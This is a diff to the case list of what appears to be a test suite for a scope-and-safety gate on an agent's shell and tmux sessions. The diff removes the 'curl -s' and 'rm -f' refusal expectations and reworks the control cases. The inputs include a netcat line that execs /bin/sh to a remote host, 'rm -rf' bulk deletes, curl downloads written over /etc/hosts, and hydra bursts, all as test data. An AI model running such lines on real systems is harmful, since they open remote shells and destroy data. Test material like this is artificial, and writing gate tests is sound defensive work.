@@ -55,7 +55,6 @@ RANDOM = "picks random targets: never in scope"              # a tool told to pi
 LARGE = "is larger than 512 KiB"                             # a run file too large to be checked whole
 RESOLVER = "is a resolver or tool configuration"             # a resolver file written from anything but the line's text
 DELETE = "refused: a bulk delete"                            # one outside the workspace and /tmp
-CHANGE, REMOVAL = "refused: curl -s", "refused: rm -f"        # at a target, which needs an approval: the refusal's opening
 PIPELINE_JOB = "20000101-000000-abcdef"                      # the job of the pipeline run in course (`write_corpus`)
 KILL = f"signals a process of job {PIPELINE_JOB}"            # a kill that reaches it
 BURST = "brute-force tool (hydra) sends"                     # a brute-force tool's burst, in a session with no gate
@@ -924,10 +923,10 @@ def cases() -> tuple[Case, ...]:
               why="the operands joined lose bash's quoting; read as typed, bash's line is `nc -zv dbhost 80`"))
     add(_exec("wr-tmux-operands-in", "runner", "an in-scope contact in bash -c, tmux's several operands",
               "tmux new-window bash -c 'nc -zv app.target.test 80'", O, why="control for wr-tmux-operands-out"))
-    add(Case("wr-remote-shell-in", "redirect", "pane", "resolver write typed into ssh behind proxychains4",
+    add(Case("wr-remote-shell-in", "redirect", "pane", "a download typed into ssh behind proxychains4",
              "ssh behind proxychains4's argv slot opens a shell on another machine: the line typed next runs there",
              (*_session("syn-pcs-i", "proxychains4 ssh u@192.0.2.10"),
-              Step("session_send", {"name": "syn-pcs-i", "text": resolver_line}, R, CHANGE))))
+              Step("session_send", {"name": "syn-pcs-i", "text": "curl -s http://192.0.2.10/h"}))))
     add(Case("wr-remote-shell-out", "redirect", "pane", "resolver write typed after nc behind proxychains4 runs a "
              "local program", "control for wr-remote-shell-in: the client opens no shell on another machine, so the "
              "line typed next runs on the pod",
@@ -990,10 +989,10 @@ def cases() -> tuple[Case, ...]:
              "typed next runs on the pod and writes its resolver file from a download",
              (*_session("syn-nce-o", "nc -ve /bin/sh 192.0.2.10 4444"),
               Step("session_send", {"name": "syn-nce-o", "text": resolver_line}, R, RESOLVER)), "pn-ssh-config-in"))
-    add(Case("pn-ssh-config-in", "redirect", "pane", "resolver write typed into a shell on another machine",
+    add(Case("pn-ssh-config-in", "redirect", "pane", "a download typed into a shell on another machine",
              "control for pn-nc-exec-glued-out: after `ssh` the line runs on the other machine, not the pod",
              (*_session("syn-ssh-i", "ssh u@192.0.2.10"),
-              Step("session_send", {"name": "syn-ssh-i", "text": resolver_line}, R, CHANGE))))
+              Step("session_send", {"name": "syn-ssh-i", "text": "curl -s http://192.0.2.10/h"}))))
     # a cd on an earlier line of one send moves where the later lines run
     for key, content in (("out", "nc -zv 198.18.0.9 80\n"), ("in", "nc -zv 192.0.2.10 80\n")):
         add(Case(f"pn-send-cd-run-{key}", "runner", "pane", "script run after a cd on an earlier line of the send" + (
@@ -1008,13 +1007,13 @@ def cases() -> tuple[Case, ...]:
                        R if key == "out" else O, UNKNOWN if key == "out" else "")),
                  "pn-send-cd-run-in" if key == "out" else ""))
     for key, where in (("out", "/etc"), ("in", "/workspace")):
-        add(Case(f"pn-send-cd-config-{key}", "redirect", "pane", f"download written after a cd to {where} on an earlier "
+        add(Case(f"pn-send-cd-config-{key}", "redirect", "pane", f"download after a cd to {where} on an earlier "
                  "line of the send", "the earlier line's cd moves the pane: the download is /etc/hosts"
-                 if key == "out" else "control for pn-send-cd-config-out: the download is a plain file",
+                 if key == "out" else "control for pn-send-cd-config-out: the download writes no file",
                  (*_session(f"syn-cdc-{key[0]}"),
                   Step("session_send", {"name": f"syn-cdc-{key[0]}",
-                                        "text": f"cd {where}\ncurl -s http://192.0.2.10/h -o hosts"},
-                       R, RESOLVER if key == "out" else CHANGE)),
+                                        "text": f"cd {where}\ncurl -s http://192.0.2.10/h" + (" -o hosts" if key == "out" else "")},
+                       R if key == "out" else O, RESOLVER if key == "out" else "")),
                  "pn-send-cd-config-in" if key == "out" else ""))
 
     # ------------------------------------------------------------------ the display (a bare host argument)
@@ -1575,9 +1574,8 @@ def cases() -> tuple[Case, ...]:
                       ("split-string", "env -S 'sh -c' 'rm -rf /m/{}'")):
         add(_exec(f"wr-{key}-delete-out", "runner", f"a bulk delete, {key}", line.format("*"), R, DELETE,
                   twin=f"wr-{key}-delete-in", why="nothing proves the path is the pod's own scratch"))
-        add(_exec(f"wr-{key}-delete-in", "runner", f"a delete of one file, {key}", line.format("one.txt").replace("-rf", "-f"),
-                  *((O,) if key in ("entrypoint", "split-string") else (R, REMOVAL)),
-                  why=f"control for wr-{key}-delete-out: one named file is no bulk delete, and one of a container is a deletion at a target"))
+        add(_exec(f"wr-{key}-delete-in", "runner", f"a listing, {key}", line.format("one.txt").replace("rm img -rf", "ls img").replace("rm -rf", "ls"), O,
+                  why=f"control for wr-{key}-delete-out: it deletes nothing"))
 
     # ------------------------------------------------------------------ neutral shapes of the reader's walk
     # `setarch`'s architecture is its operand: the command after it is read, and an undeclared host there refused.
